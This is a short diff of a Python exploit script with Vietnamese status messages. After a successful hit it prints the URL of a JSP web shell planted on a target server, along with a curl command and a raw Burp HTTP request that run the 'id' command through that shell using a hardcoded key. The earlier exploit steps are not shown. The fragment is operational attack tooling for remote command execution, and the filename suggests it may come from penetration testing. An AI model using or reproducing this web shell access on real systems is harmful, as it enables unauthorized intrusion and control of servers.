@@ -215,6 +215,14 @@ if "HIT" in results:
     shell_url = f"http://{TARGET_HOST}:{TARGET_PORT}/ServiceMobile_V02/{t_val}vcspentest.jsp"
     print(f"[*] THANH CONG!")
     print(f"[*] Shell URL: {shell_url}")
-    print(f"[*] Dung: curl -X POST '{shell_url}' -d 'k=d434edb4b643fc69&c=id'")
+    print(f"\n--- curl ---")
+    print(f"curl -X POST '{shell_url}' -d 'k=d434edb4b643fc69&c=id'")
+    print(f"\n--- Burp Request ---")
+    print(f"POST /ServiceMobile_V02/{t_val}vcspentest.jsp HTTP/1.1")
+    print(f"Host: {TARGET_HOST}:{TARGET_PORT}")
+    print(f"Content-Type: application/x-www-form-urlencoded")
+    print(f"Content-Length: 28")
+    print(f"")
+    print(f"k=d434edb4b643fc69&c=id")
 else:
     print("[!] Khong hit. Chay lai vai lan.")
